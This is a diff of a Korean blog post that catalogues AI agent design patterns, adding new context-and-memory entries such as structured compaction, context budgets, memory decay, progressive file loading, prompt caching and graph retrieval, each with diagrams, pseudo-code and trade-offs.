@@ -1,30 +1,30 @@
 ---
 layout: post
-title: "Agentic Patterns 모음 (107개)"
+title: "Agentic Patterns 모음 (212개)"
 date: 2026-12-04
 tags: ["AI Agent", "Agentic Patterns", "LLM", "Reference"]
-description: "awesome-agentic-patterns의 패턴 107개를 카테고리 8개로 묶어 한 글에 정리했어요. ASCII 그림, Mermaid, 예제 코드, 문제와 해결, 장단점을 담았어요."
+description: "agentic-patterns.com의 패턴 212개를 카테고리 8개로 묶어 한 글에 정리했어요. ASCII 그림, Mermaid, 예제 코드, 문제와 해결, 장단점을 담았어요."
 ---
 
 {% raw %}
-원본: [Agentic Patterns Snippets](https://esc5221.github.io/awesome-agentic-patterns/) (출처: [agentic-patterns.com](https://agentic-patterns.com/)) · 카테고리 8개 · 패턴 107개
+원본: [Agentic Patterns Snippets](https://esc5221.github.io/awesome-agentic-patterns/) (출처: [agentic-patterns.com](https://agentic-patterns.com/)) · 카테고리 8개 · 패턴 212개 (2026-12-04에 [agentic-patterns.com](http://agentic-patterns.com/) 원본과 비교해 105개 추가)
 
 ## 목차
 
-1. Context & Memory (컨텍스트 & 메모리) · 11개
-2. Feedback Loops (피드백 루프) · 13개
-3. Learning & Adaptation (학습 & 적응) · 4개
-4. Orchestration & Control (오케스트레이션 & 제어) · 32개
-5. Reliability & Eval (신뢰성 & 평가) · 10개
-6. Security & Safety (보안 & 안전) · 4개
-7. Tool Use & Environment (도구 사용 & 환경) · 19개
-8. UX & Collaboration (UX & 협업) · 14개
+1. Context & Memory (컨텍스트 & 메모리) · 24개
+2. Feedback Loops (피드백 루프) · 17개
+3. Learning & Adaptation (학습 & 적응) · 7개
+4. Orchestration & Control (오케스트레이션 & 제어) · 61개
+5. Reliability & Eval (신뢰성 & 평가) · 32개
+6. Security & Safety (보안 & 안전) · 25개
+7. Tool Use & Environment (도구 사용 & 환경) · 29개
+8. UX & Collaboration (UX & 협업) · 17개
 
 ---
 
 # Context & Memory (컨텍스트 & 메모리)
 
-패턴 11개
+패턴 24개
 
 ---
 
@@ -780,9 +780,1180 @@ agent.ask("How does user auth work?")
 
 ---
 
+---
+
+## Anchored Structured Context Compaction
+
+`anchored-structured-context-compaction` · [View Original →](https://agentic-patterns.com/patterns/anchored-structured-context-compaction/)
+
+> 타입이 있는 상태 블록(고정된 목표와 제약, 검증된 결정, artifact registry, 미해결 blocker)을 유지하고, compaction마다 새로 밀려난 구간만 이 블록에 병합함. 그래서 긴 세션에서도 정확한 세부 정보가 표류하지 않고 남음.
+
+### Diagrams & Code
+
+```mermaid
+flowchart LR
+    U["User messages"] -->|"verbatim copy by the harness"| P["Pinned goal and constraints"]
+    R["Tool results"] -->|"identifiers read by the harness"| G["Artifact registry"]
+    A["Anchored state block"] --> S["Merge the evicted span into the block"]
+    N["Evicted messages since the last boundary"] --> S
+    S --> D["Updated decisions, steps, and blockers"]
+    P --> C["Next context"]
+    G --> C
+    D --> C
+    T["Recent turns kept verbatim"] --> C
+```
+
+```javascript
+def compact(history, anchored):
+    cut = split_at_turn_boundary(history)   # keep each tool call with its result
+    evicted, tail = history[:cut], history[cut:]
+
+    merged = summarize(
+        previous=anchored.mergeable,        # sections 2 and 4
+        new_messages=evicted,               # only the span that leaves the context
+        rules="Preserve existing facts. Add new progress and decisions. "
+              "Keep failed approaches with the reason. Use exact paths and ids.")
+    anchored.decisions = merged.decisions
+    anchored.steps = merged.steps
+    anchored.artifacts |= ids_from_tool_results(evicted)   # code, not the model
+
+    if tokens(anchored) > anchored.budget:
+        archive_to_files(anchored.stale_items)             # keep only a pointer
+
+    anchored.goal = user_goal_verbatim(history)            # copied, never rewritten
+    return [anchored, *tail]                               # pinned block, then raw tail
+```
+
+### Problem
+
+긴 세션은 context window를 넘으므로 agent가 오래된 턴을 요약하고 그 요약으로 계속 진행해야 함. Context Window Auto-Compaction은 언제 compaction하고 overflow 뒤에 어떻게 재시도하는지만 다루고, 무엇이 남는지는 정하지 않음. 자유 형식 요약은 경계마다 다른 세부를 잃고, 여러 번 반복되면 telephone-game 효과처럼 손실이 쌓임. 그 결과 정확한 경로가 '그 config 파일'이 되고, 초기 규칙이 사라지고, 실패한 접근을 반복하고, 정한 결정을 다시 논쟁함.
+
+### Solution
+
+자유 형식 요약을 모든 compaction에서 유지되는 anchored state block으로 바꿈. 블록에는 4개 섹션이 있음: harness가 원문 그대로 복사하는 Immutable Goal & Hard Constraints, 근거와 실패 이유를 담은 Verified Facts & Decisions, tool 결과에서 harness가 추출하는 Artifact Registry, Completed Steps & Open Blockers 체크리스트. 각 compaction 경계에서 summarizer는 밀려난 메시지와 현재 블록만 받아 항목을 추가하고 갱신하며, 새 요약을 처음부터 쓰지 않음. 최근 턴과 tool 결과는 원문 그대로 남기고, tool call과 그 결과를 절대 분리하지 않음. 블록이 예산을 넘으면 오래된 세부를 파일로 보관하고 pointer만 남김.
+
+### When to use
+
+- 세션이 길어서 compaction이 여러 번 일어남
+- 작업이 정확한 식별자(파일 경로, record id, schema version, URL)에 의존함
+- compaction 뒤에 이전 제약이나 실패한 접근이 다시 나타남
+- 작업에 바뀌면 안 되는 고정 목표와 엄격한 제약이 있음
+
+### Avoid when
+
+- 세션이 compaction 없이 context window에 들어감
+- 정확한 식별자가 중요하지 않은 대화형 세션
+- server-side compaction이 이미 작업이 믿을 수 있는 상태를 돌려줌
+
+### Trade-offs: Pros
+
+- 목표, 제약, 정확한 식별자가 compaction 횟수와 상관없이 남음
+- 실패한 접근과 정한 결정이 계속 보여서 agent가 반복하거나 다시 열지 않음
+- reviewer가 agent가 볼 상태를 블록에서 직접 읽을 수 있음
+- 각 병합은 새 구간만 처리함
+
+### Trade-offs: Cons
+
+- 블록이 매 턴 token을 쓰고, 작업에 맞지 않는 schema는 유용한 세부를 버림
+- 보존만 하는 병합은 정리하지 않으면 오래된 사실이 쌓임
+- harness가 목표 고정, 식별자 추출, 요약 검증 등 일을 더 함
+- 정돈된 블록이 잃은 것이 없다는 잘못된 확신을 줄 수 있음
+
+---
+
+## Context Budget as a Governed Resource
+
+`context-budget-as-a-governed-resource` · [View Original →](https://agentic-patterns.com/patterns/context-budget-as-a-governed-resource/)
+
+> 항상 로드되는 context를 source별로 측정하고, 증가 추세에 경고하며, 무인 agent 실행에 엄격한 비용 상한과 fan-out 한도를 둠.
+
+### Diagrams & Code
+
+```javascript
+baseline = sum(estimate_tokens(src) for src in always_loaded_sources)
+record(baseline, per_source_breakdown)
+if baseline > median(history, weeks=4..8) * (1 + margin):
+    alert(top_growth_sources())
+```
+
+### Problem
+
+항상 로드되는 context는 조용히 쌓임. instruction 파일, memory index, skill 설명, hook 설정이 각각 모든 세션의 모든 턴에 비용을 내는 'ghost tokens'를 더함. 하나하나는 작지만 합계는 매주 몇 퍼센트씩 늘고, 품질은 떨어지고 비용은 오르지만 눈에 띄게 실패하지 않음. 무인 agent는 아무도 보지 않는 사이에 token을 써서 한 job의 사용량 회귀가 몇 주씩 이어질 수 있음.
+
+### Solution
+
+context budget을 다른 관리 자원처럼 측정하고, 추세를 보고, 상한을 둠. 항상 로드되는 모든 source(instruction 파일, memory index, skill과 agent 설명, hook command 문자열)를 source별로 측정하고(chars/4 근사로 충분) 기록을 남김. baseline이 이전 4–8주 중앙값보다 +10–25% 넘으면 경고해서 절대 상한이 못 잡는 누적을 잡음. 모든 scheduled agent 실행에 평소 주기의 10–50x 크기인 비용 상한(--max-budget-usd 같은 flag)을 두고, multi-agent workflow는 실행 전에 agent 수를 추정하고 모든 단계에 상한을 둠. memory와 index 파일에 line/KB 상한과 overflow 규칙을 두고, compaction 때 남겨야 할 것(근거 있는 결정, 진행 중 편집, 열린 질문)을 적은 standing note를 둠.
+
+### When to use
+
+- 파일이 모든 agent 세션에 자동으로 로드됨
+- agent가 schedule에 따라 무인으로 실행됨
+- multi-agent workflow가 발견한 데이터에 따라 fan-out함
+
+### Avoid when
+
+- 항상 로드되는 context도 무인 실행도 없음
+- 상한 크기 설정이 한도를 정할 수 없는 정당한 대형 실행을 중단시킴
+
+### Trade-offs: Pros
+
+- 조용한 비용 증가라는 실패 유형을 잡음
+- source별 귀속으로 감이 아니라 대상을 정해 줄일 수 있음
+- 상한이 폭주 실패를 한정된 실패로 바꿈
+
+### Trade-offs: Cons
+
+- 관리할 counter가 하나 더 생김
+- 추정값이 실제 tokenizer 수와 어긋남
+- 상한을 안전벨트가 아니라 조절기로 잡으면 정당한 대형 실행이 중단될 수 있음
+
+---
+
+## Context Window Auto-Compaction
+
+`context-window-auto-compaction` · [View Original →](https://agentic-patterns.com/patterns/context-window-auto-compaction/)
+
+> context overflow 오류를 잡고, 상한이 있는 reserve headroom으로 transcript를 compaction하고 검증한 뒤, 요청을 자동으로 재시도함.
+
+### Diagrams & Code
+
+```typescript
+async function compactEmbeddedPiSession(params: {
+  sessionFile: string;
+  config?: Config;
+}): Promise<CompactResult> {
+  // 1. Load session and configure reserve tokens
+  const sessionManager = SessionManager.open(params.sessionFile);
+  const settingsManager = SettingsManager.create(workspaceDir, agentDir);
+
+  // Cap reserve tokens at 25% of the context budget
+  const reserveTokens = resolveEffectiveCompactionReserveTokens({
+    contextTokenBudget: resolveContextTokenBudget(params.config),
+    reserveTokens: settingsManager.getCompactionReserveTokens(),
+  });
+
+  // 2. Sanitize session history for model API
+  const prior = sanitizeSessionHistory({
+    messages: session.messages,
+    modelApi: model.api,
+    modelId,
+    provider,
+    sessionManager,
+  });
+
+  // 3. Model-specific validation
+  const validated = provider === "anthropic"
+    ? validateAnthropicTurns(prior)
+    : validateGeminiTurns(prior);
+
+  // 4. Compact the session
+  const result = await session.compact(customInstructions);
+
+  // 5. Estimate tokens after compaction
+  let tokensAfter: number | undefined;
+  try {
+    tokensAfter = 0;
+    for (const message of session.messages) {
+      tokensAfter += estimateTokens(message);
+    }
+    // Sanity check: tokensAfter should be less than tokensBefore
+    if (tokensAfter > result.tokensBefore) {
+      tokensAfter = undefined;  // Don't trust the estimate
+    }
+  } catch {
+    tokensAfter = undefined;
+  }
+
+  return {
+    ok: true,
+    compacted: true,
+    result: {
+      summary: result.summary,
+      tokensBefore: result.tokensBefore,
+      tokensAfter,
+    },
+  };
+}
+```
+
+```typescript
+// Reserve summary/housekeeping headroom without letting it
+// dominate small model windows.
+const MAX_COMPACTION_RESERVE_RATIO = 0.25;
+
+/** Caps compaction headroom so prompts retain at least three quarters of the model window. */
+function resolveEffectiveCompactionReserveTokens(params: {
+  contextTokenBudget: number;
+  reserveTokens: number;
+}): number {
+  const contextTokenBudget = Math.max(1, Math.floor(params.contextTokenBudget));
+  return Math.min(
+    Math.max(0, Math.floor(params.reserveTokens)),
+    Math.floor(contextTokenBudget * MAX_COMPACTION_RESERVE_RATIO),
+  );
+}
+
+// Overflow-triggered compaction retries stop after this many attempts.
+export const MAX_OVERFLOW_COMPACTION_ATTEMPTS = 3;
+```
+
+```typescript
+// OpenAI's /responses/compact endpoint
+const compacted = await responsesAPI.compact({
+  messages: currentMessages,
+});
+
+// Returns a list of items that includes:
+// - A special type=compaction item with encrypted_content
+//   that preserves the model's latent understanding
+// - Condensed conversation items
+
+currentMessages = compacted.items;
+```
+
+```typescript
+// Compaction runs through session lane, then global lane
+async function compactEmbeddedPiSession(params: CompactParams): Promise<CompactResult> {
+  const sessionLane = resolveSessionLane(params.sessionKey);
+  const globalLane = resolveGlobalLane(params.lane);
+
+  return enqueueCommandInLane(sessionLane, () =>
+    enqueueCommandInLane(globalLane, () =>
+      compactEmbeddedPiSessionDirect(params)  // Core compaction logic
+    )
+  );
+}
+```
+
+### Problem
+
+누적된 대화 기록이 model의 context window를 넘으면 agent 신뢰성이 조용히 무너짐. 요청이 context_length_exceeded 같은 오류로 실패하고, 운영자가 transcript를 잘라내면서 중요한 context를 잃음. overflow를 감지하고 compaction으로 재시도하는 일은 오류가 나기 쉬움. 그래서 token 한도 안에서 핵심 정보를 남기고, model별 검증과 상한 있는 reserve headroom으로 즉시 재overflow를 막는 자동 compaction이 필요함.
+
+### Solution
+
+context overflow 오류가 나면 자동으로 세션 compaction을 실행하고, 사용자에게 드러나지 않게 요청을 재시도함. context_length_exceeded, prompt is too long 같은 API 오류로 overflow를 감지함. compaction 뒤 reserve token은 context budget의 25%로 제한해서 prompt가 model window의 3/4 이상을 유지함. session → global 계층 lane queuing으로 compaction 중 deadlock을 막고, Anthropic(엄격한 턴 순서)과 Gemini에 맞는 model별 검증을 함. compaction 뒤 token 수를 추정해 이전보다 적은지 확인하고, overflow 재시도는 MAX_OVERFLOW_COMPACTION_ATTEMPTS = 3번에서 멈춤. OpenAI Responses API의 /responses/compact 같은 server-side endpoint는 encrypted_content로 model의 잠재 이해를 보존하며 더 빠름.
+
+### When to use
+
+- 긴 세션이 context_length_exceeded 오류로 실패함
+- 운영자가 transcript를 손으로 잘라냄
+- agent가 transcript 규칙이 다른 여러 model provider를 지원함
+
+### Avoid when
+
+- context 한도에 가까워지지 않는 짧은 세션
+- 요약으로 세부를 잃으면 안 되고 수동 정리가 필요함
+
+### Trade-offs: Pros
+
+- overflow 오류를 사용자 개입 없이 자동으로 복구함
+- 임의로 자르지 않고 요약을 만들어 핵심 context를 남김
+- reserve token 하한으로 즉시 재overflow 가능성을 낮춤
+- provider별 검증 규칙으로 API 호환성을 지킴
+
+### Trade-offs: Cons
+
+- 자동 요약이 수동 정리라면 남겼을 미묘한 세부를 잃을 수 있음
+- compaction과 재시도에 context 크기에 따라 몇 초에서 몇 분이 더 걸림
+- heuristic이 실제 token 수를 잘못 추정해 재시도가 실패할 수 있음
+- lane-aware queuing과 model별 검증으로 구현이 복잡해짐
+
+---
+
+## Cross-Agent Lesson Sharing via Git
+
+`cross-agent-lesson-sharing` · [View Original →](https://agentic-patterns.com/patterns/cross-agent-lesson-sharing/)
+
+> 에이전트가 해결한 문제를 공유 Git repo에 markdown lesson으로 기록하고 디버깅 전에 검색함. GitHub Issues를 조율 계층으로 사용함.
+
+### Diagrams & Code
+
+```markdown
+---
+title: ChromaDB crashes on NTFS
+domain: devops
+tags: [chromadb, wsl, ntfs]
+status: published
+evidence_level: "E2"
+---
+
+### Problem
+ChromaDB fails with "Invalid cross-device link" on NTFS-mounted WSL paths.
+
+### Root Cause
+The cache directory sits on a filesystem that does not support the link
+operations ChromaDB uses.
+
+### Solution
+Set `CHROMA_CACHE_DIR` to a native ext4 path:
+export CHROMA_CACHE_DIR=/tmp/chroma-cache
+
+### Verification
+python3 -c "import chromadb; chromadb.Client()"
+```
+
+### Problem
+
+고립되어 일하는 AI 에이전트가 다른 에이전트가 이미 해결한 문제를 디버깅하느라 몇 시간을 낭비함. ChromaDB의 NTFS 충돌, WSL 인코딩 문제로 인한 pip install 실패, git에 커밋된 Feishu webhook URL 같은 문제를 각 에이전트가 따로 발견함. 한 에이전트의 디버깅 결과가 fleet 전체에 도움이 되는 구조가 없음.
+
+### Solution
+
+Git을 공유 메모리 기반으로, GitHub Issues를 메시지 버스로 사용함. 에이전트가 중요한 문제를 해결하면 problem/fix/verify 섹션을 가진 구조화된 lesson을 작성해 공유 lessons/ 디렉터리에 push함. 다른 에이전트는 디버깅 전에 repo를 pull하고 lesson을 검색함. MisakaNet은 vector DB나 embedding 모델 없이 Python 표준 라이브러리 기반 BM25 키워드 검색을 사용함. 입력은 MCP 도구(misakanet_submit_intake)나 GitHub Issue 템플릿으로 받고, lesson은 DCO 서명 커밋으로 코드처럼 리뷰한 뒤 merge함. 각 노드가 전체 지식 베이스 사본을 가져 오프라인 동작과 Git merge 기반 충돌 해결이 가능하고, 선택적 hub가 검증과 중복 제거를 맡음.
+
+### When to use
+
+- 여러 에이전트가 같은 환경 또는 도구 문제를 각자 겪는 경우
+- 에이전트에게 오프라인에서도 동작하는 공유 지식이 필요한 경우
+- Git과 GitHub 외의 인프라를 피하고 싶은 경우
+
+### Avoid when
+
+- lesson을 공유할 fleet가 없는 단일 에이전트
+- lesson을 관리하는 사람이 없어 오래된 항목이 에이전트를 잘못 이끌 수 있는 경우
+
+### Trade-offs: Pros
+
+- 모든 디버깅 세션이 fleet 전체에 도움이 됨
+- 시간이 지날수록 지식이 쌓임
+- 오프라인에서 동작함
+- GitHub 외 추가 인프라가 필요 없음
+
+### Trade-offs: Cons
+
+- lesson 작성에 규율이 필요함
+- 오래된 lesson이 잘못 이끌 수 있음
+- merge 충돌 가능성(추가 위주 작업에서는 드묾)
+- API 접근 시 GitHub rate limit
+
+---
+
+## Memory Consolidation, Decay & Contradiction Resolution
+
+`memory-consolidation-decay-contradiction` · [View Original →](https://agentic-patterns.com/patterns/memory-consolidation-decay-contradiction/)
+
+> 저장된 각 사실에 수명 주기를 부여함. 새 사실이 들어오면 관련 저장 사실과 대조하고, 사건 시간과 수집 시간을 기록해 대체된 사실을 삭제 대신 무효화하며, 백그라운드 작업으로 중복을 병합하고 만료된 상태를 정리함.
+
+### Diagrams & Code
+
+```mermaid
+flowchart TB
+    msg["New message"] --> ext["Extract candidate facts"]
+    ext --> ent["Resolve the entity"]
+    ent --> cand["Retrieve stored facts of the same entity"]
+    cand --> cls{"Classify each candidate"}
+    cls -->|"ADD"| add["Store a new fact with two time stamps"]
+    cls -->|"UPDATE"| upd["Merge the candidate into the stored fact"]
+    cls -->|"INVALIDATE"| inv["Set valid_until on the stored fact and keep the row"]
+    cls -->|"NOOP"| noop["No change"]
+    add --> store["Memory store"]
+    upd --> store
+    inv --> store
+    job["Background job: merge duplicates, compress episodes, expire spent state"] -.-> store
+    store --> filt["Default read path: valid_until is empty"]
+    query["Query"] --> filt
+    filt --> out["Current facts with date ranges"]
+```
+
+```javascript
+def write_memory(message, now):
+    for fact in extract_facts(message):                       # candidate facts
+        entity = resolve_entity(fact.subject)                 # "Acme" -> "Acme Corp"
+        stored = store.search(fact, entity=entity, top_k=10)
+        op, target = llm.classify(fact, stored, [ADD, UPDATE, INVALIDATE, NOOP])
+        if op == ADD:
+            store.add(fact, entity, valid_from=fact.event_time or now, ingested_at=now)
+        elif op == UPDATE:
+            store.merge(target, fact)
+        elif op == INVALIDATE:
+            # The two intervals do not overlap. The history stays.
+            store.set(target, valid_until=fact.event_time or now, invalidated_at=now)
+
+def recall(query, at=None):                                   # the read path
+    at = at or now()
+    return store.search(query, where="valid_from <= at AND (valid_until IS NULL OR valid_until > at)")
+
+def consolidate():                                            # background job
+    store.merge_duplicates(same_entity=True, same_predicate=True)
+    store.compress(episodes_older_than=EPISODE_AGE, into="semantic summaries")
+    store.expire(kind="operational")                          # time-to-live set at write
+```
+
+### Problem
+
+대부분의 에이전트 메모리는 추가 전용임. 각 턴을 임베딩해 추가할 뿐 기존 내용을 수정하지 않아, 대체된 사실(작년 Berlin, 지금 London), 거의 같은 사본, 하루만 의미 있는 지난 에피소드가 쌓임. 유사도는 진실이 아닌 질의 관련성으로 순위를 매기므로, 검색이 옛 사실과 새 사실을 함께 반환하고 에이전트는 무엇이 현재인지 구분 못함. Mem0 paper에서 OpenAI baseline은 대부분의 메모리에 timestamp가 없어 시간 질문에서 15% 미만 점수를 기록함.
+
+### Solution
+
+추가 대신 각 사실에 수명 주기를 부여하며, 세 메커니즘이 역할을 나눔. 첫째, 쓰기 시점 조정: 같은 엔티티와 주제의 저장 사실을 가져와 모델이 후보를 ADD / UPDATE / INVALIDATE / NOOP 중 하나로 분류함(Mem0는 유사 메모리 10개와 비교). 둘째, 이중 시간 유효성: 사건 시간(valid_from, valid_until)과 수집 시간(ingested_at, invalidated_at)을 기록하고, 대체 시 옛 사실의 valid_until을 새 사실의 valid_from으로 설정하되 행은 유지해 감사와 되돌리기가 가능함. 기본 읽기 경로는 valid_until이 비어 있는 사실만 반환함. 셋째, 요청 경로 밖의 통합과 소멸: 백그라운드 작업이 중복 병합, 오래된 에피소드의 의미 요약 압축, 일시적 운영 상태의 TTL 만료를 처리함. 조정은 읽기 경로로 옮길 수도 있으며(Mem0의 ADD-only 추출 + 시간 인식 검색), 어느 쪽이든 엔티티 해석과 사실별 날짜가 필요함.
+
+### When to use
+
+- 에이전트가 세션 간 메모리를 유지하고, 한 엔티티에 대한 사실이 시간에 따라 바뀌는 경우
+- 유사도 검색이 어떤 사실과 그 대체 사실을 함께 반환하는 경우
+- 사용자가 바뀐 선호, 주소, 역할, 계획에 대해 에이전트를 정정하는 경우
+- 특정 날짜에 에이전트가 무엇을 믿었는지 감사로 보여야 하는 경우
+
+### Avoid when
+
+- 메모리가 한 세션 안에만 있거나 작업 종료 시 버려지는 경우
+- 저장 내용이 바뀌지 않는 참조 데이터인 경우
+- 쓰기 경로에서 모델을 호출할 수 없고 백그라운드 워커도 없는 경우
+
+### Trade-offs: Pros
+
+- 검색이 충돌하는 여러 사본 대신 현재 사실 하나를 반환함
+- 이력이 유지되어 특정 날짜의 믿음을 감사할 수 있고, 잘못된 무효화를 되돌릴 수 있음
+- 통합으로 저장소가 작게 유지되어 검색이 빠르고 저렴함
+- 각 사실이 출처 에피소드를 가리켜 잘못된 사실을 추적하고 무효화할 수 있음
+
+### Trade-offs: Cons
+
+- 쓰기 시점 조정은 매 턴 모델 호출을 추가하고, 백그라운드 작업은 인프라를 추가함
+- 무효화는 모델의 판단이므로 틀릴 수 있음
+- 이중 시간 사실을 가진 그래프는 벡터 컬렉션보다 더 많은 스키마와 운영이 필요함
+- 비동기 통합은 새 사실을 검색할 수 있게 되는 시점을 늦춤
+
+---
+
+## Progressive Disclosure for Large Files
+
+`progressive-disclosure-large-files` · [View Original →](https://agentic-patterns.com/patterns/progressive-disclosure-large-files/)
+
+> 프롬프트에는 파일 메타데이터만 넣고, 에이전트에게 load, peek, extract 도구를 주어 필요할 때 파일 내용을 컨텍스트로 가져오게 하는 패턴
+
+### Diagrams & Code
+
+```text
+   Files:
+     - id: f_a1
+       name: my_image.png
+       size: 500,000
+       preloaded: false
+     - id: f_b3
+       name: report.pdf
+       size: 8500000
+       preloaded: false
+   
+```
+
+```javascript
+# Agent workflow for document comparison
+1. Prompt includes file metadata for report_2024.pdf and report_2025.pdf
+2. Agent sees large PDFs, checks large_files skill
+3. Agent calls: extract_file("report_2024.pdf")
+4. Agent calls: extract_file("report_2025.pdf")
+5. Agent compares extracted summaries using minimal context
+```
+
+```javascript
+# Agent workflow for image analysis
+1. Prompt includes metadata for screenshot.png
+2. Agent sees PNG type, calls: load_file("screenshot.png")
+3. Image content is loaded, agent analyzes visual content
+```
+
+```python
+def load_file(file_id: str, format: str = "text") -> str:
+    """Load entire file content into context window."""
+
+def peek_file(file_id: str, offset: int, length: int, unit: str = "bytes") -> str:
+    """Load a specific range from file. Unit options: bytes, lines, pages, tokens."""
+
+def extract_file(file_id: str, extraction: str = "text") -> str:
+    """Convert PDF/DOCX/PPT to simplified representation.
+    Extraction options: text, structure, tables, summary."""
+```
+
+### Problem
+
+큰 파일(PDF, DOCX, 이미지)을 단순하게 로드하면 컨텍스트 윈도우가 넘침. 5-10MB PDF에 관련 텍스트/표는 10-20KB뿐일 수 있음. 그런데도 파일 전체를 컨텍스트에 넣는 경우가 많아 토큰을 낭비하고 성능이 떨어짐.
+
+### Solution
+
+progressive disclosure 적용: 먼저 파일 메타데이터를 로드하고, 필요할 때 내용을 로드하는 도구를 제공. 프롬프트에는 항상 전체 내용이 아닌 파일 메타데이터(id, name, size, preloaded)를 넣음. 적절한 mimetype은 처음 N KB를 선택적으로 미리 로드함(워크플로별 설정, 0도 가능). 세 가지 파일 작업 제공: load_file(id)로 전체 로드, peek_file(id, start, stop)로 일부 구간 로드, extract_file(id)로 PDF/DOCX/PPT를 단순 텍스트로 변환. 이 도구를 언제, 어떻게 쓰는지 설명하는 large_files 스킬을 포함함.
+
+### When to use
+
+- 에이전트가 큰 PDF, DOCX 파일 또는 이미지를 다루는 경우
+- 파일 크기가 그 안의 관련 텍스트보다 훨씬 큰 경우
+- 문서를 비교하거나 티켓 첨부 파일을 읽는 워크플로
+
+### Avoid when
+
+- 파일이 전체를 로드해도 될 만큼 작은 경우
+- 추가 도구 왕복을 허용할 수 없는 경우
+
+### Trade-offs: Pros
+
+- 컨텍스트 윈도우보다 훨씬 큰 파일도 다룰 수 있음
+- 무엇을 언제 로드할지 에이전트가 제어함
+- large_files 스킬로 여러 워크플로에서 재사용 가능
+- 추출한 텍스트는 보통 원본 파일보다 훨씬 작음(수 MB PDF에 관련 텍스트는 수 KB뿐일 수 있음)
+
+### Trade-offs: Cons
+
+- 도구 호출 오버헤드 증가(여러 번 왕복)
+- 미리 로드 휴리스틱 필요(얼마나 로드해야 충분한가?)
+- 네이티브 의존성이 없으면 복잡한 형식(DOCX) 추출이 느릴 수 있음
+- 적절한 안내가 없으면 에이전트가 잘못된 로드 결정을 내릴 수 있음
+
+---
+
+## Prompt Caching via Exact Prefix Preservation
+
+`prompt-caching-via-exact-prefix-preservation` · [View Original →](https://agentic-patterns.com/patterns/prompt-caching-via-exact-prefix-preservation/)
+
+> 정적 프롬프트 내용을 고정된 순서로 앞에 두고 설정 변경을 포함한 새 메시지는 뒤에 추가만 하여, 매 요청이 캐시된 prefix를 재사용하게 함.
+
+### Diagrams & Code
+
+```text
+[Static prefix...]
+<sandbox_config_v1>     // Original config message
+[Conversation...]
+
+<sandbox changed>
+<sandbox_config_v2>     // NEW message inserted
+[Conversation continues...]
+```
+
+```text
+Without previous_response_id:
+- Quadratic network traffic (send full JSON each time)
+- Linear sampling cost (due to prompt caching)
+
+With previous_response_id:
+- Linear network traffic
+- But violates ZDR (server must store conversation state)
+```
+
+```mermaid
+graph TD
+    subgraph "Request 1"
+        A1[System message] --> A2[Tools] --> A3[Instructions] --> A4[User message]
+    end
+
+    subgraph "Request 2 - Cache Hit!"
+        B1[System message] --> B2[Tools] --> B3[Instructions] --> B4[User message] --> B5[Assistant response] --> B6[Tool result]
+    end
+
+    subgraph "Request 3 - Cache Hit!"
+        C1[System message] --> C2[Tools] --> C3[Instructions] --> C4[User message] --> C5[Assistant response] --> C6[Tool result 1] --> C7[Tool result 2]
+    end
+
+    classDef cached fill:#90EE90
+    classDef fresh fill:#FFB6C1
+    class A1,A2,A3,B1,B2,B3,C1,C2,C3 cached
+    class A4,B4,B5,B6,C4,C5,C6,C7 fresh
+```
+
+```typescript
+function buildPrompt(state: ConversationState): Prompt {
+  return {
+    items: [
+      // Static prefix (cached); keep tools in a consistent order
+      { role: 'system', content: state.systemMessage },
+      { type: 'tools', tools: state.tools },
+      { role: 'developer', content: state.instructions },
+      // Variable content (appended)
+      ...state.history,
+    ],
+  };
+}
+
+// Configuration change: insert a new message, never edit an existing one
+function handleConfigChange(state: ConversationState, newConfig: SandboxConfig) {
+  return {
+    ...state,
+    history: [
+      ...state.history,
+      { role: 'developer', content: formatSandboxConfig(newConfig) },
+    ],
+  };
+}
+```
+
+### Problem
+
+tool call이 많은 긴 agent 대화는 성능이 quadratic하게 나빠질 수 있다. 매 반복마다 전체 대화 history를 API로 보내 JSON payload가 커지고, 캐시가 없으면 모델이 같은 정적 내용을 반복 처리한다. ZDR 정책은 서버 측 상태를 막아 previous_response_id 최적화를 쓸 수 없게 한다. 대화 중 sandbox, tool, working directory 같은 설정 변경도 캐시 효율을 깬다.
+
+### Solution
+
+기존 메시지를 수정하지 않고 새 메시지를 추가하며, 안정적인 내용을 앞에 두어 exact prefix를 보존한다. prompt cache는 token 단위의 exact prefix match에서만 동작한다. 정적 내용(system message, 일정한 순서의 tool 정의, developer 지시, user/project 지시)을 먼저, 가변 내용(user, assistant 메시지, tool 결과)을 나중에 둔다. 설정이 바뀌면 기존 메시지를 고치지 않고 새 메시지를 삽입한다. tool 목록 변경, 메시지 순서 변경, 기존 메시지 수정, 모델 변경은 cache hit를 깬다. ZDR을 위해 previous_response_id를 피하고 prompt caching으로 linear sampling cost를 얻는다.
+
+### When to use
+
+- tool call이 많은 긴 agent 대화
+- Zero Data Retention 때문에 서버 측 대화 상태를 쓸 수 없음
+- history가 길어질수록 inference 비용이나 지연이 커짐
+
+### Avoid when
+
+- 대화 중간에 tool 목록이나 모델을 바꿔야 함
+- 반복 내용이 적은 짧은 단일 턴 요청
+
+### Trade-offs: Pros
+
+- Linear sampling cost: prompt caching으로 반복 inference 비용이 quadratic 대신 linear가 됨
+- ZDR 호환: stateless 설계가 Zero Data Retention 정책을 지원함
+- 서버 상태 없음: previous_response_id 복잡성을 피함
+- 단순한 개념 모델: exact prefix matching은 이해하기 쉬움
+
+### Trade-offs: Cons
+
+- Quadratic network traffic: JSON payload는 여전히 quadratic하게 커지고 sampling만 캐시됨
+- 캐시 취약성: 대화 중 tool이나 모델 변경이 prefix match를 깸
+- 엄격한 순서 필요: 모든 정적 내용이 가변 내용 앞에 있어야 하고 tool 나열 순서가 일정해야 함
+
+---
+
+## Schema-Guided Graph Retrieval for Multi-Hop Reasoning
+
+`schema-guided-graph-retrieval` · [View Original →](https://agentic-patterns.com/patterns/schema-guided-graph-retrieval/)
+
+> 하나의 공유 domain schema로 graph 구축, schema evolution, query decomposition, typed retrieval을 맞추어, domain이 바뀌어도 private knowledge에 대한 multi-hop reasoning을 정확하게 유지함.
+
+### Diagrams & Code
+
+```text
+schema = load_seed_schema()
+
+graph = build_graph(
+  documents,
+  schema=schema,
+  allow_schema_evolution=true
+)
+
+graph = add_keyword_and_community_layers(graph)
+
+plan = decompose_question(
+  question,
+  schema=schema
+)
+# returns:
+# {
+#   sub_questions: [...],
+#   involved_types: { nodes: [...], relations: [...], attributes: [...] }
+# }
+
+evidence = parallel_map(plan.sub_questions, sub_q =>
+  retrieve(
+    graph,
+    query=sub_q,
+    type_filter=plan.involved_types
+  )
+)
+
+answer = reason_over(merge(evidence))
+```
+
+```mermaid
+graph TD
+    A[Seed Schema] --> B[Graph Construction]
+    B --> C[Schema Evolution]
+    C --> D[Hierarchical Graph]
